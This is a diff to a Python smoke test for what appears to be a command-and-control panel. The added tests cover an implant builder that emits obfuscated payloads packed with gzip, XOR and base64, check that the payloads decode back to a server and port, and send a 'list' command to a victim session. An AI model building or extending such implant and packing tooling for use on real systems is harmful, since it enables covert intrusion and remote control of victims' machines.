@@ -1,7 +1,10 @@
 #!/usr/bin/env python3
 """End-to-end smoke test: fake implant -> C2 listener -> REST API -> result."""
+import base64
+import gzip
 import json
 import os
+import re
 import socket
 import sys
 import threading
@@ -118,6 +121,18 @@ def main():
 
     st, txt = http("/api/implant?host=1.2.3.4&port=9443")
     check("implant builder", st == 200 and '$Server = "1.2.3.4"' in txt and "$Port = 9443" in txt)
+
+    st, packed = http("/api/implant?host=1.2.3.4&port=9443&pack=1")
+    check("packed implant builder", st == 200 and '$d = "' in packed and '$env:WTA' in packed)
+    m = re.search(r'\$d = "([^"]+)"', packed) if isinstance(packed, str) else None
+    if m:
+        obf = base64.b64decode(m.group(1))
+        raw = bytes(b ^ server.PACK_KEY[i % len(server.PACK_KEY)] for i, b in enumerate(obf))
+        decoded = gzip.decompress(raw).decode("utf-8", "replace")
+        check("packed payload roundtrip", '$Server = "1.2.3.4"' in decoded and "$Port = 9443" in decoded)
+
+    st, r = http("/api/session/wta-smoke-1/command", "POST", {"type": "list", "arg": "."})
+    check("new command types accepted", st == 200 and bool(r.get("id")))
 
     st, page = http("/")
     check("panel html served", st == 200 and "Sessions / Victims" in page)
